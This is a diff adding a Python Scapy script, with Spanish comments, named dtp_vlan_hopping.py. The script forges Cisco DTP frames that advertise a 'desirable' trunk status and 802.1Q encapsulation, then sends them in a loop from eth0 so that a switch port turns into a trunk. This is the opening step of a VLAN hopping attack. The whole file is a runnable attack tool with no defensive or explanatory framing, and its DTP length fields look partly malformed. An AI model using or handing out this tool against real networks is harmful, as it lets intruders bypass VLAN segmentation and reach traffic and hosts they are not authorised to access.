@@ -1,0 +1,61 @@
+#!/usr/bin/env python3
+# dtp_vlan_hopping.py
+
+from scapy.all import *
+import struct
+
+def create_dtp_frame(src_mac, interface="eth0"):
+    """
+    Crea un frame DTP para negociar trunk
+    """
+    # DTP multicast address
+    dtp_multicast = "01:00:0c:cc:cc:cc"
+    
+    # Ethernet header
+    eth = Ether(dst=dtp_multicast, src=src_mac)
+    
+    # LLC SNAP
+    llc = LLC(dsap=0xaa, ssap=0xaa, ctrl=0x03)
+    snap = SNAP(OUI=0x00000c, code=0x2004)  # DTP
+    
+    # DTP Header
+    dtp_version = 0x01
+    
+    # TLVs (Type-Length-Value)
+    # Domain
+    domain_tlv = struct.pack('!BB', 0x01, 0x00) + b"ITLA\x00"
+    
+    # Status (desirable - quiere ser trunk)
+    status_tlv = struct.pack('!BB', 0x03, 0x05) + b"\x84"  # 0x84 = desirable
+    
+    # Type (ISL/802.1Q)
+    type_tlv = struct.pack('!BB', 0x04, 0x05) + b"\xa5"  # 802.1Q
+    
+    # Neighbor
+    neighbor_tlv = struct.pack('!BB', 0x05, 0x0d) + bytes.fromhex(src_mac.replace(':', ''))
+    
+    dtp_payload = bytes([dtp_version]) + domain_tlv + status_tlv + type_tlv + neighbor_tlv
+    
+    packet = eth / llc / snap / Raw(load=dtp_payload)
+    return packet
+
+def send_dtp_attack(interface="eth0"):
+    """
+    Envía frames DTP para negociar trunk
+    """
+    src_mac = get_if_hwaddr(interface)
+    
+    print(f"[*] Enviando frames DTP desde {src_mac}...")
+    print(f"    Objetivo: Negociar puerto como trunk")
+    
+    pkt = create_dtp_frame(src_mac, interface)
+    
+    # Enviar continuamente
+    print("[*] Enviando... (Presiona Ctrl+C para detener)")
+    try:
+        sendp(pkt, iface=interface, loop=1, inter=2)
+    except KeyboardInterrupt:
+        print("\n[+] Detenido")
+
+if __name__ == "__main__":
+    send_dtp_attack(interface="eth0")
